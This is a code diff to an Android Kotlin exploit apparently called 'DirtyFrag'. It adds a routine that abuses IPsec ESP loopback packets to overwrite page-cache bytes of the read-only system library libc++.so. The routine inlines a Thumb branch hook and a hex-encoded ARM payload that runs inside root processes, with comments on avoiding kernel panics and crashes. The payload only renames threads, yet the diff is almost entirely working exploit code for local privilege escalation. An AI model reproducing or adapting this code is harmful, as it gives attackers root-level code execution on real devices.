@@ -47,6 +47,7 @@ object DirtyFrag {
         senderPort: Int,
         path: String,
         offset: Int,
+        seq: Int,
         iv: ByteArray,
     ): Int
 
@@ -146,7 +147,7 @@ object DirtyFrag {
             val d = aes.doFinal(old)
             val iv = ByteArray(16) { (d[it].toInt() xor DESIRED[it].toInt()).toByte() }
 
-            val rc = nativeSendEsp(encap.port, spiObj.spi, senderPort, f.absolutePath, OFF, iv)
+            val rc = nativeSendEsp(encap.port, spiObj.spi, senderPort, f.absolutePath, OFF, 1, iv)
             Thread.sleep(250)
 
             val after = ByteArray(16)
@@ -165,6 +166,122 @@ object DirtyFrag {
             runCatching { encap?.close() }
         }
     }
+
+    // ---- sentry hook experiment -------------------------------------------
+    //
+    // The first 4 bytes of std::__1::basic_ostream<char>::sentry::sentry are
+    // replaced with a Thumb B.W to a payload that lives in a locale function
+    // init never calls.  The payload runs prctl(PR_SET_NAME,"DFHIT"), then
+    // re-executes the two instructions it displaced (push {r4,lr}; mov r4,r0)
+    // and branches back to sentry+4, so the function behaves exactly as before
+    // and the only observable effect is a renamed thread in uid-0 processes.
+    //
+    // Nothing is written to disk: this is a page-cache edit and a reboot clears
+    // it.  Offsets are file offsets, converted from the ELF vaddrs in the pulled
+    // libc++.so (sentry 0x442c0 -> 0x432c0).
+    //
+    // THE PAYLOAD MUST LIVE IN THE SAME 4 KiB PAGE AS THE HOOK.  It used to sit
+    // at 0x52528, fourteen pages away, and that was a real defect: the write
+    // lands in the page cache only, never dirties the page, and a page that gets
+    // evicted comes back from disk with the original bytes -- at which point the
+    // branch lands in the middle of some untouched libc++ instruction and the
+    // process dies with no prctl trace.  Landing inside page 0x43 makes hook and
+    // payload resident together, so one page either holds both or neither.
+    //
+    // The landing site is basic_istream<wchar_t>::seekg (vaddr 0x440b8, 220
+    // bytes).  The page has no zero padding at all -- it is packed with
+    // basic_ostream methods -- so a function has to be sacrificed, and a
+    // wide-character stream seek is the one nothing on this path calls.
+    private const val LIBCXX = "/system/lib/libc++.so"
+    private const val SENTRY_OFF = 0x432c0
+    private const val PAYLOAD_OFF = 0x430b8
+
+    fun hookLibcxx(ctx: Context): String {
+        val hook = byteArrayOf(0xff.toByte(), 0xf7.toByte(), 0xfa.toByte(), 0xbe.toByte())
+        val payload = hexToBytes(
+            "2de98f100f2005a100220023ac2700dfbde88f1010b5044600f0f8b844464849540000bf"
+        )
+        if (payload.size != 36) return "df-hook: payload is ${payload.size} bytes, expected 36"
+
+        val f = File(LIBCXX)
+        val oldA = ByteArray(16)
+        val oldB = ByteArray(48)
+        runCatching {
+            RandomAccessFile(f, "r").use { it.seek(SENTRY_OFF.toLong()); it.readFully(oldA) }
+            RandomAccessFile(f, "r").use { it.seek(PAYLOAD_OFF.toLong()); it.readFully(oldB) }
+        }.onFailure { return "df-hook: cannot read $LIBCXX ($it)" }
+
+        val regionA = hook + oldA.copyOfRange(4, 16)
+        val regionB = payload + oldB.copyOfRange(36, 48)
+
+        var encap: IpSecManager.UdpEncapsulationSocket? = null
+        var spiObj: IpSecManager.SecurityParameterIndex? = null
+        var transform: IpSecTransform? = null
+        try {
+            val ipsec = ctx.getSystemService(Context.IPSEC_SERVICE) as IpSecManager
+            val loopback = InetAddress.getByName("127.0.0.1")
+            encap = ipsec.openUdpEncapsulationSocket()
+            spiObj = ipsec.allocateSecurityParameterIndex(loopback)
+            val key = ByteArray(32).also { SecureRandom().nextBytes(it) }
+            val senderPort = DatagramSocket(0).use { it.localPort }
+            transform = IpSecTransform.Builder(ctx)
+                .setEncryption(IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, key))
+                .setIpv4Encapsulation(encap, senderPort)
+                .buildTransportModeTransform(loopback, spiObj)
+
+            val aes = Cipher.getInstance("AES/ECB/NoPadding")
+            aes.init(Cipher.DECRYPT_MODE, SecretKeySpec(key, "AES"))
+
+            var seq = 100
+            var sent = 0
+            // PAYLOAD FIRST, HOOK LAST.  The other order leaves a window in which
+            // sentry already branches to a landing site that still holds the code
+            // we are about to replace, so every process that calls into streams
+            // during that window runs the old function with foreign arguments.
+            // Measured 2026-11-05 18:13: system_server died with SIGSEGV at
+            // 0xfffffff4 while the hook was going in ahead of the payload.
+            for ((base, region) in listOf(PAYLOAD_OFF to regionB, SENTRY_OFF to regionA)) {
+                var i = 0
+                while (i < region.size) {
+                    val want = region.copyOfRange(i, i + 16)
+                    val old = ByteArray(16)
+                    RandomAccessFile(f, "r").use { it.seek((base + i).toLong()); it.readFully(old) }
+                    val d = aes.doFinal(old)
+                    val iv = ByteArray(16) { (d[it].toInt() xor want[it].toInt()).toByte() }
+                    val rc = nativeSendEsp(
+                        encap.port, spiObj.spi, senderPort, LIBCXX, base + i, seq++, iv
+                    )
+                    if (rc != 0) return "df-hook: send at ${Integer.toHexString(base + i)} rc=$rc"
+                    sent++
+                    i += 16
+                }
+            }
+            Thread.sleep(300)
+
+            val nowA = ByteArray(16)
+            val nowB = ByteArray(36)
+            RandomAccessFile(f, "r").use { it.seek(SENTRY_OFF.toLong()); it.readFully(nowA) }
+            RandomAccessFile(f, "r").use { it.seek(PAYLOAD_OFF.toLong()); it.readFully(nowB) }
+            val line = "df-hook sent=$sent sentry_ok=${nowA.contentEquals(regionA)} " +
+                "payload_ok=${nowB.contentEquals(payload)} hook=${hex(nowA.copyOfRange(0, 4))}"
+            Log.i(TAG, line)
+            // A wrong patch kills init and panics the kernel within milliseconds,
+            // taking logcat with it.  Persist the verdict first.
+            runCatching { File(f.parentFile, "dfhook.log").writeText(line + "\n") }
+            return line
+        } catch (t: Throwable) {
+            val line = "df-hook failed: ${t.javaClass.simpleName}: ${t.message}"
+            Log.e(TAG, line, t)
+            return line
+        } finally {
+            runCatching { transform?.close() }
+            runCatching { spiObj?.close() }
+            runCatching { encap?.close() }
+        }
+    }
+
+    private fun hexToBytes(s: String): ByteArray =
+        ByteArray(s.length / 2) { s.substring(it * 2, it * 2 + 2).toInt(16).toByte() }
 
     private fun hex(b: ByteArray): String {
         val sb = StringBuilder(b.size * 2)
